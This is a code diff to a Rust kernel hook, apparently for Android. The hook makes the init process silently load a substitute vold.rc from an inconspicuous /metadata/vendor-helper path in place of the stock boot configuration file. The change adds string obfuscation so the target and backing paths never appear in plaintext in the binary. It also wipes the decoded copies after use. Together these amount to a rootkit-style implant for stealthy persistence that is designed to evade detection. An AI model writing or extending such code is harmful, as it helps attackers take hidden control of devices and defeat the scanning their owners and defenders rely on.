@@ -52,10 +52,16 @@
 //! mix-up (they are equal for init) and keeps a bad offset table on the **safe** side: a mismatch
 //! only means "do not redirect", never "redirect the wrong task".
 
-/// Path init asks for (/system/etc/init/hw/init.rc).
+/// Path init asks for (/system/etc/init/vold.rc).
 ///
 /// Non-NUL-terminated: used for byte-exact comparison against struct filename->name.
+/// Host tests compare against the plaintext constant; on aarch64 the runtime comparison uses
+/// the obfuscated copy so `.rodata` never contains the plaintext path.
+#[cfg(test)]
 pub const TARGET_PATH: &[u8] = b"/system/etc/init/vold.rc";
+
+/// Encoded `/system/etc/init/vold.rc` (no trailing NUL).
+pub const TARGET_PATH_ENC: &[u8] = &crate::obf::encode(b"/system/etc/init/vold.rc");
 
 /// Whether the init.rc redirect is enabled in this build.
 ///
@@ -65,10 +71,15 @@ pub const TARGET_PATH: &[u8] = b"/system/etc/init/vold.rc";
 pub const REDIRECT_ENABLED: bool = true;
 
 /// Path actually served. Neutral on purpose: `ls /metadata` is available to every app.
+#[cfg(test)]
 pub const BACKING_PATH: &[u8] = b"/metadata/vendor-helper/vold.rc";
 
 /// NUL-terminated form of BACKING_PATH, handed to getname_kernel.
+#[cfg(test)]
 pub const BACKING_CSTR: &[u8] = b"/metadata/vendor-helper/vold.rc\0";
+
+/// Encoded NUL-terminated backing path.
+pub const BACKING_CSTR_ENC: &[u8] = &crate::obf::encode(b"/metadata/vendor-helper/vold.rc\0");
 
 /// Start of the ERR_PTR range (MAX_ERRNO == 4095).
 /// Diagnostic switch: when set, a matching lookup/open is answered with -ENOENT instead of the
@@ -80,7 +91,10 @@ pub const DIAGNOSTIC_FAIL_TARGET: bool = false;
 pub const ERR_PTR_MIN: u64 = 0xFFFF_FFFF_FFFF_F000;
 
 /// Invariant between the two backing constants: the C string is exactly one byte longer.
+#[cfg(test)]
 const _: () = assert!(BACKING_PATH.len() + 1 == BACKING_CSTR.len());
+const _: () = assert!(BACKING_CSTR_ENC.len() == BACKING_CSTR_PLAIN_LEN);
+const BACKING_CSTR_PLAIN_LEN: usize = 32;
 
 /// What the hook should do with one lookup.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -94,7 +108,7 @@ pub enum Verdict {
 /// Whether the name (without NUL) is exactly the redirect target.
 #[must_use]
 pub fn path_is_target(name: &[u8]) -> bool {
-    name == TARGET_PATH
+    crate::obf::slice_eq(name, TARGET_PATH_ENC)
 }
 
 /// Whether a stock return value is an ERR_PTR rather than a pointer.
@@ -153,17 +167,7 @@ unsafe fn is_target_filename(filename_ptr: u64) -> bool {
     if !handshake::is_valid_kernel_ptr(name_ptr) {
         return false;
     }
-    let p = name_ptr as *const u8;
-    for (i, want) in TARGET_PATH.iter().enumerate() {
-        // SAFETY: Bounded read of at most TARGET_PATH.len() bytes from a validated kernel string.
-        let got = unsafe { core::ptr::read_volatile(p.add(i)) };
-        if got != *want {
-            return false;
-        }
-    }
-    // Exact match also requires the terminator right here (no prefix, no suffix).
-    // SAFETY: One byte past the compared range, still inside the caller's C string.
-    unsafe { core::ptr::read_volatile(p.add(TARGET_PATH.len())) == 0 }
+    unsafe { crate::obf::eq(name_ptr, TARGET_PATH_ENC) }
 }
 
 /// Whether the current task is the init process (pid == 1 and tgid == 1).
@@ -193,11 +197,12 @@ unsafe fn prepare(filename_ptr: u64, writable: bool) -> Option<u64> {
         return None;
     }
     let is_init = unsafe { is_init_subject() };
-    // The name already matched above; the pure policy is re-run here so the decision itself stays
-    // host-testable (same predicate, same byte-exact comparison).
-    match verdict(TARGET_PATH, writable, is_init) {
-        Verdict::Redirect => handshake::stub_kernel_base_from(crate::fast_stub_rva()),
-        Verdict::PassThrough => None,
+    let redirect =
+        crate::initrc::REDIRECT_ENABLED && is_init && !writable && !DIAGNOSTIC_FAIL_TARGET;
+    if redirect {
+        handshake::stub_kernel_base_from(crate::fast_stub_rva())
+    } else {
+        None
     }
 }
 
@@ -215,12 +220,14 @@ unsafe fn redirect_with_fallback(
     a4: u64,
     is_open: bool,
 ) -> HookOutcome {
+    let mut backing = [0u8; BACKING_CSTR_ENC.len()];
+    crate::obf::unmask(BACKING_CSTR_ENC, &mut backing);
     for use_creds in [true, false] {
         let out = unsafe {
             handshake::redirect_file_call(
                 kernel_base,
                 saved_x18,
-                BACKING_CSTR,
+                &backing,
                 orig_va,
                 dfd,
                 a2,
@@ -231,9 +238,11 @@ unsafe fn redirect_with_fallback(
             )
         };
         if !needs_fallback(out.value as u64) {
+            crate::obf::volatile_zero(&mut backing);
             return out;
         }
     }
+    crate::obf::volatile_zero(&mut backing);
     extern "C" {
         fn call_kernel(target: u64, saved_x18: u64, a0: u64, a1: u64, a2: u64, a3: u64) -> i64;
         fn call_kernel5(
@@ -349,6 +358,9 @@ mod tests {
         assert_eq!(BACKING_PATH, b"/metadata/vendor-helper/vold.rc");
         assert_eq!(BACKING_CSTR.last(), Some(&0));
         assert_eq!(BACKING_CSTR.len(), BACKING_PATH.len() + 1);
+        let mut dec = [0u8; 36];
+        let n = crate::obf::unmask(BACKING_CSTR_ENC, &mut dec);
+        assert_eq!(dec.get(..n).unwrap_or_default(), BACKING_CSTR);
     }
 
     #[test]
